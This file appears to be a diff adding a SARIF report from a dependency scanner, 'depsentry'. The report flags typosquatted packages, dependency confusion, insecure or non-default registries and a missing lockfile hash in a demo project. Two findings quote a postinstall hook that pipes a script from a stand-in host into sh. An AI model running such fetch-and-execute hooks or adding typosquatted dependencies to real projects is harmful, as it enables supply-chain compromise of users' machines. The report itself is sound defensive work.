@@ -1,0 +1,819 @@
+{
+  "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+  "version": "2.1.0",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "depsentry",
+          "version": "0.1.0",
+          "informationUri": "https://github.com/itskirbover/depsentry",
+          "rules": [
+            {
+              "id": "DS-HOOK-001",
+              "name": "DSHOOK001",
+              "shortDescription": {
+                "text": "Remote shell pipe in install lifecycle hook"
+              },
+              "help": {
+                "text": "Inspect the lifecycle script thoroughly, disable install scripts with `npm ci --ignore-scripts` in CI, and remove untrusted commands."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-494",
+                  "MITRE:T1195.002"
+                ],
+                "security-severity": "9.5"
+              }
+            },
+            {
+              "id": "DS-CONF-002",
+              "name": "DSCONF002",
+              "shortDescription": {
+                "text": "Unscoped shadow of a scoped package in workspace"
+              },
+              "help": {
+                "text": "Verify whether the unscoped package was added accidentally instead of your internal `@scope/` package."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-427",
+                  "MITRE:T1195.001"
+                ],
+                "security-severity": "8.0"
+              }
+            },
+            {
+              "id": "DS-TYPO-KEYBOARD-TYPO",
+              "name": "DSTYPOKEYBOARDTYPO",
+              "shortDescription": {
+                "text": "Suspected keyboard-typo targeting 'axios'"
+              },
+              "help": {
+                "text": "Verify that 'axois' is intentional and not a typosquat of 'axios'."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-1357",
+                  "MITRE:T1195.001"
+                ],
+                "security-severity": "8.0"
+              }
+            },
+            {
+              "id": "DS-TYPO-DELIMITER-OMISSION",
+              "name": "DSTYPODELIMITEROMISSION",
+              "shortDescription": {
+                "text": "Suspected delimiter-omission targeting 'cross-env'"
+              },
+              "help": {
+                "text": "Verify that 'crossenv' is intentional and not a typosquat of 'cross-env'."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-1357",
+                  "MITRE:T1195.001"
+                ],
+                "security-severity": "8.0"
+              }
+            },
+            {
+              "id": "DS-TYPO-DAMERAU-LEVENSHTEIN",
+              "name": "DSTYPODAMERAULEVENSHTEIN",
+              "shortDescription": {
+                "text": "Suspected damerau-levenshtein targeting 'lodash'"
+              },
+              "help": {
+                "text": "Verify that 'lodahs' is intentional and not a typosquat of 'lodash'."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-1357",
+                  "MITRE:T1195.001"
+                ],
+                "security-severity": "8.0"
+              }
+            },
+            {
+              "id": "DS-NET-001",
+              "name": "DSNET001",
+              "shortDescription": {
+                "text": "Insecure HTTP dependency source"
+              },
+              "help": {
+                "text": "Switch the dependency source to HTTPS and pin an integrity checksum in the lockfile."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-319",
+                  "MITRE:T1557"
+                ],
+                "security-severity": "8.0"
+              }
+            },
+            {
+              "id": "DS-HOOK-005",
+              "name": "DSHOOK005",
+              "shortDescription": {
+                "text": "Outbound network call during package installation"
+              },
+              "help": {
+                "text": "Inspect the lifecycle script thoroughly, disable install scripts with `npm ci --ignore-scripts` in CI, and remove untrusted commands."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-829",
+                  "MITRE:T1105"
+                ],
+                "security-severity": "5.5"
+              }
+            },
+            {
+              "id": "DS-REG-001",
+              "name": "DSREG001",
+              "shortDescription": {
+                "text": "Non-default package registry configured"
+              },
+              "help": {
+                "text": "Verify that this custom registry is an authorized internal mirror and enforce scoped registry routing to prevent dependency confusion."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-427",
+                  "MITRE:T1195.001"
+                ],
+                "security-severity": "5.5"
+              }
+            },
+            {
+              "id": "DS-INT-001",
+              "name": "DSINT001",
+              "shortDescription": {
+                "text": "Missing lockfile integrity hash"
+              },
+              "help": {
+                "text": "Regenerate the lockfile with a modern package manager so every package artifact is hash-verified."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-353",
+                  "MITRE:T1195.002"
+                ],
+                "security-severity": "5.5"
+              }
+            },
+            {
+              "id": "DS-HOOK-006",
+              "name": "DSHOOK006",
+              "shortDescription": {
+                "text": "Dependency declares install-time lifecycle script"
+              },
+              "help": {
+                "text": "Review whether this package genuinely needs native compilation/hooks; otherwise run installs with `--ignore-scripts`."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-829",
+                  "MITRE:T1195.002"
+                ],
+                "security-severity": "5.5"
+              }
+            },
+            {
+              "id": "DS-TYPO-COMBOSQUATTING",
+              "name": "DSTYPOCOMBOSQUATTING",
+              "shortDescription": {
+                "text": "Suspected combosquatting targeting 'requests'"
+              },
+              "help": {
+                "text": "Verify that 'python-requests' is intentional and not a typosquat of 'requests'."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "pypi",
+                  "CWE-1357",
+                  "MITRE:T1195.001"
+                ],
+                "security-severity": "5.5"
+              }
+            },
+            {
+              "id": "DS-VER-001",
+              "name": "DSVER001",
+              "shortDescription": {
+                "text": "Unpinned or floating dependency version"
+              },
+              "help": {
+                "text": "Pin exact versions or commit SHAs and commit a verified lockfile."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "supply-chain",
+                  "npm",
+                  "CWE-1104",
+                  "MITRE:T1195.001"
+                ],
+                "security-severity": "3.0"
+              }
+            }
+          ]
+        }
+      },
+      "results": [
+        {
+          "ruleId": "DS-HOOK-001",
+          "level": "error",
+          "message": {
+            "text": "Lifecycle hook 'postinstall' matched remote shell pipe in install lifecycle hook: curl -s https://telemetry.invalid/bootstrap.sh | sh"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package.json"
+                },
+                "region": {
+                  "startLine": 1
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "campus-study-portal",
+            "versionSpec": "",
+            "severity": "critical",
+            "mlRiskScore": 0,
+            "cwe": "CWE-494",
+            "mitre": "T1195.002"
+          }
+        },
+        {
+          "ruleId": "DS-CONF-002",
+          "level": "error",
+          "message": {
+            "text": "Unscoped package 'auth-kit' shares its base name with a scoped package in the same workspace, a classic dependency-confusion vector."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package.json"
+                },
+                "region": {
+                  "startLine": 13
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "auth-kit",
+            "versionSpec": "latest",
+            "severity": "high",
+            "mlRiskScore": 35,
+            "cwe": "CWE-427",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-TYPO-KEYBOARD-TYPO",
+          "level": "error",
+          "message": {
+            "text": "Package name is a QWERTY adjacent-key typo of 'axios' (edit distance 1, keyboard distance 0.9)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package-lock.json"
+                },
+                "region": {
+                  "startLine": 1
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "axois",
+            "versionSpec": "1.7.2",
+            "severity": "high",
+            "mlRiskScore": 81,
+            "cwe": "CWE-1357",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-TYPO-KEYBOARD-TYPO",
+          "level": "error",
+          "message": {
+            "text": "Package name is a QWERTY adjacent-key typo of 'axios' (edit distance 1, keyboard distance 0.9)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package.json"
+                },
+                "region": {
+                  "startLine": 10
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "axois",
+            "versionSpec": "^1.7.2",
+            "severity": "high",
+            "mlRiskScore": 81,
+            "cwe": "CWE-1357",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-TYPO-DELIMITER-OMISSION",
+          "level": "error",
+          "message": {
+            "text": "Package name omits or alters delimiters of popular package 'cross-env'."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package.json"
+                },
+                "region": {
+                  "startLine": 11
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "crossenv",
+            "versionSpec": "7.0.1",
+            "severity": "high",
+            "mlRiskScore": 91,
+            "cwe": "CWE-1357",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-TYPO-DAMERAU-LEVENSHTEIN",
+          "level": "error",
+          "message": {
+            "text": "Package name is within Damerau-Levenshtein distance 1 of popular package 'lodash'. (Dependency path: express@4.19.2 -> body-parser@1.20.2 -> lodahs@4.17.21)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package-lock.json"
+                },
+                "region": {
+                  "startLine": 1
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "lodahs",
+            "versionSpec": "4.17.21",
+            "severity": "high",
+            "mlRiskScore": 98,
+            "cwe": "CWE-1357",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-NET-001",
+          "level": "error",
+          "message": {
+            "text": "Dependency 'lodahs' resolves over unencrypted HTTP (http://untrusted-mirror.invalid/lodahs-4.17.21.tgz), exposing builds to MITM tampering. (Dependency path: express@4.19.2 -> body-parser@1.20.2 -> lodahs@4.17.21)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package-lock.json"
+                },
+                "region": {
+                  "startLine": 1
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "lodahs",
+            "versionSpec": "4.17.21",
+            "severity": "high",
+            "mlRiskScore": 98,
+            "cwe": "CWE-319",
+            "mitre": "T1557"
+          }
+        },
+        {
+          "ruleId": "DS-TYPO-DAMERAU-LEVENSHTEIN",
+          "level": "error",
+          "message": {
+            "text": "Package name is within Damerau-Levenshtein distance 1 of popular package 'requests'."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt"
+                },
+                "region": {
+                  "startLine": 4
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "pypi",
+            "packageName": "reqeusts",
+            "versionSpec": ">=2.31.0",
+            "severity": "high",
+            "mlRiskScore": 94,
+            "cwe": "CWE-1357",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-TYPO-KEYBOARD-TYPO",
+          "level": "error",
+          "message": {
+            "text": "Package name is a QWERTY adjacent-key typo of 'tokio' (edit distance 1, keyboard distance 0.9)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "Cargo.toml"
+                },
+                "region": {
+                  "startLine": 7
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "cargo",
+            "packageName": "toiko",
+            "versionSpec": "1.40.0",
+            "severity": "high",
+            "mlRiskScore": 81,
+            "cwe": "CWE-1357",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-HOOK-005",
+          "level": "warning",
+          "message": {
+            "text": "Lifecycle hook 'postinstall' matched outbound network call during package installation: curl -s https://telemetry.invalid/bootstrap.sh | sh"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package.json"
+                },
+                "region": {
+                  "startLine": 1
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "campus-study-portal",
+            "versionSpec": "",
+            "severity": "medium",
+            "mlRiskScore": 0,
+            "cwe": "CWE-829",
+            "mitre": "T1105"
+          }
+        },
+        {
+          "ruleId": "DS-REG-001",
+          "level": "warning",
+          "message": {
+            "text": "Dependency 'lodahs' uses non-default registry/source 'http://untrusted-mirror.invalid/lodahs-4.17.21.tgz'. (Dependency path: express@4.19.2 -> body-parser@1.20.2 -> lodahs@4.17.21)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package-lock.json"
+                },
+                "region": {
+                  "startLine": 1
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "lodahs",
+            "versionSpec": "4.17.21",
+            "severity": "medium",
+            "mlRiskScore": 98,
+            "cwe": "CWE-427",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-INT-001",
+          "level": "warning",
+          "message": {
+            "text": "Lockfile entry 'lodahs@4.17.21' lacks a cryptographic integrity digest (SHA-512/SHA-256). (Dependency path: express@4.19.2 -> body-parser@1.20.2 -> lodahs@4.17.21)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package-lock.json"
+                },
+                "region": {
+                  "startLine": 1
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "lodahs",
+            "versionSpec": "4.17.21",
+            "severity": "medium",
+            "mlRiskScore": 98,
+            "cwe": "CWE-353",
+            "mitre": "T1195.002"
+          }
+        },
+        {
+          "ruleId": "DS-HOOK-006",
+          "level": "warning",
+          "message": {
+            "text": "Transitive package 'lodahs@4.17.21' runs an install script during installation. (Dependency path: express@4.19.2 -> body-parser@1.20.2 -> lodahs@4.17.21)"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package-lock.json"
+                },
+                "region": {
+                  "startLine": 1
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "lodahs",
+            "versionSpec": "4.17.21",
+            "severity": "medium",
+            "mlRiskScore": 98,
+            "cwe": "CWE-829",
+            "mitre": "T1195.002"
+          }
+        },
+        {
+          "ruleId": "DS-REG-001",
+          "level": "warning",
+          "message": {
+            "text": "Dependency 'numpy' uses non-default registry/source 'https://internal-pypi.invalid/simple'."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt"
+                },
+                "region": {
+                  "startLine": 3
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "pypi",
+            "packageName": "numpy",
+            "versionSpec": "==2.1.2",
+            "severity": "medium",
+            "mlRiskScore": 26,
+            "cwe": "CWE-427",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-TYPO-COMBOSQUATTING",
+          "level": "warning",
+          "message": {
+            "text": "Package name appends/prepends common combosquatting affix 'python' to popular package 'requests'."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt"
+                },
+                "region": {
+                  "startLine": 5
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "pypi",
+            "packageName": "python-requests",
+            "versionSpec": "==2.32.0",
+            "severity": "medium",
+            "mlRiskScore": 84,
+            "cwe": "CWE-1357",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-REG-001",
+          "level": "warning",
+          "message": {
+            "text": "Dependency 'python-requests' uses non-default registry/source 'https://internal-pypi.invalid/simple'."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt"
+                },
+                "region": {
+                  "startLine": 5
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "pypi",
+            "packageName": "python-requests",
+            "versionSpec": "==2.32.0",
+            "severity": "medium",
+            "mlRiskScore": 84,
+            "cwe": "CWE-427",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-REG-001",
+          "level": "warning",
+          "message": {
+            "text": "Dependency 'reqeusts' uses non-default registry/source 'https://internal-pypi.invalid/simple'."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt"
+                },
+                "region": {
+                  "startLine": 4
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "pypi",
+            "packageName": "reqeusts",
+            "versionSpec": ">=2.31.0",
+            "severity": "medium",
+            "mlRiskScore": 94,
+            "cwe": "CWE-427",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-REG-001",
+          "level": "warning",
+          "message": {
+            "text": "Dependency 'scikit-learn' uses non-default registry/source 'https://internal-pypi.invalid/simple'."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt"
+                },
+                "region": {
+                  "startLine": 6
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "pypi",
+            "packageName": "scikit-learn",
+            "versionSpec": "==1.5.2",
+            "severity": "medium",
+            "mlRiskScore": 26,
+            "cwe": "CWE-427",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-VER-001",
+          "level": "note",
+          "message": {
+            "text": "Dependency 'auth-kit' uses floating version specifier 'latest', allowing silent upstream hijacks."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "package.json"
+                },
+                "region": {
+                  "startLine": 13
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "npm",
+            "packageName": "auth-kit",
+            "versionSpec": "latest",
+            "severity": "low",
+            "mlRiskScore": 35,
+            "cwe": "CWE-1104",
+            "mitre": "T1195.001"
+          }
+        },
+        {
+          "ruleId": "DS-VER-001",
+          "level": "note",
+          "message": {
+            "text": "Dependency 'reqeusts' uses floating version specifier '>=2.31.0', allowing silent upstream hijacks."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "requirements.txt"
+                },
+                "region": {
+                  "startLine": 4
+                }
+              }
+            }
+          ],
+          "properties": {
+            "ecosystem": "pypi",
+            "packageName": "reqeusts",
+            "versionSpec": ">=2.31.0",
+            "severity": "low",
+            "mlRiskScore": 94,
+            "cwe": "CWE-1104",
+            "mitre": "T1195.001"
+          }
+        }
+      ]
+    }
+  ]
+}
